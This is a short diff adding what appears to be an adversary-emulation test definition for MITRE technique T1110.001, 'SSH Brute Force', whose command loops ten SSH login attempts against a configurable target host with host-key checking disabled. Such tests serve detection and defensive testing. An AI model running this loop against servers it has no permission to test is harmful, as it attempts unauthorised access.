@@ -1,0 +1,13 @@
+attack_technique: T1110.001
+display_name: SSH Brute Force
+input_arguments:
+  target_host:
+    description: Target SSH server
+    type: String
+    default: localhost
+executor:
+  command: |
+    for i in {1..10}; do
+      ssh -o StrictHostKeyChecking=no -o ConnectTimeout=1 user@$target_host
+    done
+  cleanup_command: echo "Cleanup complete"
